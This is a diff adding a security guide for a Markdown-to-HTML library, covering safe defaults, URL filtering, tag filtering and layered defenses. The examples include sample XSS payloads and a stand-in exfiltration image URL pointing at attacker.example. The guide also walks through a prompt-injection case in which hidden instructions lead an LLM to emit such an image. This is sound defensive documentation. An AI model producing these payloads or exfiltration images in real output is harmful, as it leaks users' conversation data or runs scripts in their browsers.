@@ -1,0 +1,254 @@
+---
+title: "Security Considerations"
+guide-section: "Advanced Usage"
+tags: [Security, HTML]
+---
+
+Markdown from users and LLMs can hold raw HTML, `javascript:` links, and images that load from
+anywhere. multimark's defaults leave out the first two, and `url_filter=` handles the third.
+
+## The Default Is Safe
+
+By default, multimark leaves raw HTML out of the output, and blanks the URLs of links with
+dangerous schemes. So untrusted Markdown (user comments, forum posts, uploaded documents, LLM
+replies) can't put scripts or other HTML into the page, which is how cross-site scripting (XSS)
+works. Links and images can still point anywhere, though, which
+[Controlling Where Links and Images Point](#controlling-where-links-and-images-point) covers.
+
+```{python}
+from multimark import markdown_to_html
+
+# Untrusted input with malicious HTML
+untrusted = """
+Check this out:
+
+<script>document.cookie</script>
+
+<img src=x onerror="alert('xss')">
+"""
+
+print(markdown_to_html(untrusted))
+```
+
+Both the `<script>` block and the `<img>` tag are replaced with comments, and the rest of the
+text is kept.
+
+## What Gets Stripped
+
+When `unsafe=False` (the default), the following are all replaced with
+`<!-- raw HTML omitted -->`:
+
+- Block-level HTML (e.g., `<div>`, `<table>`, `<script>`)
+- Inline HTML (e.g., `<span>`, `<img>`, `<a>` tags written directly)
+
+Markdown's own link and image syntax isn't affected: only HTML written into the Markdown is left
+out. A link or image with a dangerous URL scheme
+(`javascript:`, `vbscript:`, `file:`, or a `data:` URL that isn't a PNG, GIF, JPEG, or
+WebP image) keeps its text but gets an empty URL.
+
+```{python}
+# Markdown links work fine (they produce safe, well-formed HTML)
+print(markdown_to_html("[Click here](https://example.com)"))
+
+# But raw <a> tags are stripped
+print(markdown_to_html('<a href="javascript:alert(1)">Click</a>'))
+
+# And a dangerous URL in a Markdown link is blanked
+print(markdown_to_html("[Click](javascript:alert(1))"))
+```
+
+## Controlling Where Links and Images Point
+
+Safe mode blocks raw HTML and dangerous URL schemes, but a Markdown link or image can still
+point anywhere on the web. For images, that matters even in text that looks harmless. A browser
+fetches an image as soon as the page shows it, so an image's URL can carry data off to the
+server it names without anyone clicking anything. That's how a prompt injection gets data out of
+an LLM chat. Instructions hidden in a web page or document that the model reads can get it to
+write an image like `![](https://attacker.example/log?d=...)`, with private details from the
+conversation in the URL. The attacker's server receives them the moment the reply is shown:
+
+```{mermaid}
+%%{init: {"sequence": {"width": 120, "actorMargin": 40, "mirrorActors": false}}}%%
+sequenceDiagram
+    participant Model
+    participant App
+    participant Browser
+    participant Attacker as attacker.example
+    Note over Model: Reads hidden<br/>instructions
+    Model->>App: An image whose URL<br/>holds a secret
+    alt without url_filter=
+        App->>Browser: HTML with the image
+        Browser->>Attacker: GET /log?d=secret
+    else with url_filter=
+        App->>Browser: HTML without it
+        Note over Browser,Attacker: Nothing is fetched
+    end
+```
+
+The `url_filter=` argument decides where each link and image may point. It's a function that's
+called as `url_filter(url, image)` for each link and image, with its URL and whether it's an
+image. It returns the URL to use (the same one or another), or `None` to drop the link or image
+and keep only its text. A dropped image leaves its description. Here's a filter that keeps links
+but drops every image:
+
+```{python}
+reply = """\
+Here's the [report](https://posit.co/reports/q3) you asked for.
+![](https://attacker.example/log?d=the-secret-from-earlier)
+"""
+
+print(markdown_to_html(reply, url_filter=lambda url, image: None if image else url))
+```
+
+The function sees every link and image after parsing. That includes autolinks, reference-style
+links, and the bare URLs that the `autolink` extension turns into links. Each URL has its
+entities and backslash escapes decoded already, so it's the URL that the link really goes to.
+
+### Allowing Only Trusted Hosts
+
+To keep links and images that point to hosts you trust, check the host that the URL names:
+
+```{python}
+from urllib.parse import urlsplit
+
+TRUSTED_HOSTS = {"posit.co", "github.com"}
+
+
+def trusted_only(url, image):
+    """Keep links and images to trusted hosts over HTTPS, and drop the rest."""
+    parts = urlsplit(url)
+    if parts.scheme == "https" and parts.hostname in TRUSTED_HOSTS:
+        return url
+    return None
+
+
+reply = """\
+See [the docs](https://posit.co/docs) and [this page](https://posit.co.attacker.example).
+
+![A chart](https://github.com/posit-dev/multimark/raw/main/chart.png)
+"""
+
+print(markdown_to_html(reply, url_filter=trusted_only))
+```
+
+Compare the parsed host rather than the start of the URL. Both
+`https://posit.co.attacker.example` and `https://posit.co@attacker.example` start with
+`https://posit.co`, but neither goes there. This filter also drops relative URLs, which
+have no host. To keep them, return `url` when `parts.scheme` and `parts.netloc` are both
+empty.
+
+### Rewriting URLs
+
+A filter can also change URLs. Here, relative links are resolved against the page they were
+written for:
+
+```{python}
+from urllib.parse import urljoin
+
+BASE = "https://github.com/posit-dev/multimark/blob/main/"
+
+print(
+    markdown_to_html(
+        "See [the guide](user_guide/08-security.qmd).",
+        url_filter=lambda url, image: urljoin(BASE, url),
+    )
+)
+```
+
+Safe mode still applies to the URL the function returns. A `javascript:` URL that it returns is
+blanked like any other. URLs in raw HTML aren't passed to the function, so keep `unsafe=False`
+when filtering untrusted text. With `partial=True` (see
+[Streaming LLM Output](12-streaming.qmd)), a link whose URL is still arriving reaches the
+filter with an empty URL until the rest of the URL comes in.
+
+## When to Use `unsafe=True`
+
+Sometimes you need raw HTML kept:
+
+- You control the Markdown source entirely (e.g., your own documentation)
+- You're building a static site generator whose authors are trusted
+- You need to embed custom HTML components (videos, widgets, forms)
+
+In these cases, `unsafe=True` is fine, since the input comes from people you trust:
+
+```{python}
+# Trusted content: embedding a video player
+trusted = """\
+## Demo Video
+
+<video controls width="640">
+  <source src="demo.mp4" type="video/mp4">
+</video>
+
+The video above shows the installation process.
+"""
+
+print(markdown_to_html(trusted, unsafe=True))
+```
+
+## Tag Filtering as a Middle Ground
+
+The `tagfilter` GFM extension sits between leaving all HTML out and keeping all of it. With
+`unsafe=True`, it lets most HTML through, but escapes a set of dangerous tags: `<textarea>`,
+`<style>`, `<xmp>`, `<iframe>`, `<noembed>`, `<noframes>`, `<script>`, and `<plaintext>`.
+
+```{python}
+# tagfilter + unsafe: allow safe HTML, block dangerous tags
+mixed = """\
+<div class="note">This is fine</div>
+
+<script>alert('blocked')</script>
+
+<em>Also fine</em>
+"""
+
+print(markdown_to_html(mixed, unsafe=True, extensions=["tagfilter"]))
+```
+
+The dangerous tags have their opening `<` replaced with `&lt;`, so the browser shows them as
+text rather than running them. Other tags, like `<div>` and `<em>`, pass through. This is what
+GitHub does with user content. It's a filter of a few tags, though, not a sanitizer: other tags
+keep their attributes, event handlers like `onerror` among them. So it's for HTML from authors
+you mostly trust, not from strangers.
+
+## HTML from Other Places
+
+The same defaults apply where multimark writes HTML, or a tree, for something else:
+
+- `Table.to_gt()` writes a cell's formatting as HTML for Great Tables. Raw HTML (except `<br>`)
+  and dangerous URLs are left out unless `unsafe=True`, and the text of the other cells is
+  escaped (see [Great Tables](16-extracting-tables.qmd#great-tables)).
+- `markdown_to_json()` drops `html` nodes from the tree and blanks dangerous URLs (see
+  [JSON and mdast](15-json-ast.qmd#safety)).
+
+The HTML that a `math_renderer=` function returns is the exception: it goes into the output as it
+is, even without `unsafe=True`. The function gets the TeX as it was written, so it has to escape
+whatever it puts in the HTML as text (see
+[Rendering Math Yourself](03-gfm-extensions.qmd#rendering-math-yourself)).
+
+## Defense in Depth
+
+For applications that show user-generated content, multimark's default is the first line of
+defense, but it shouldn't be the only one:
+
+::: {.details summary="Recommended security layers" type="tip" icon="shield"}
+
+1. **Keep `unsafe=False`** (the default). This leaves out raw HTML and `javascript:` links,
+   the usual ways in for XSS, when the Markdown is converted.
+
+2. **Use `tagfilter`** if you need some HTML from authors you trust. It escapes the most
+   dangerous tags and lets the rest through.
+
+3. **Filter link and image URLs** with `url_filter=` when the text comes from a model or
+   anyone else you don't trust. Images in particular can send data to the server they name.
+
+4. **Run an HTML sanitizer**, such as [nh3](https://github.com/messense/nh3), over the
+   rendered HTML if it could hold HTML you didn't write, as with `unsafe=True`, or if you want
+   a second check.
+
+5. **Set Content-Security-Policy headers** on your web server to prevent inline script
+   execution regardless of what HTML reaches the browser.
+
+:::
+
+With these layers, a mistake in any one of them doesn't leave your users open to an attack.
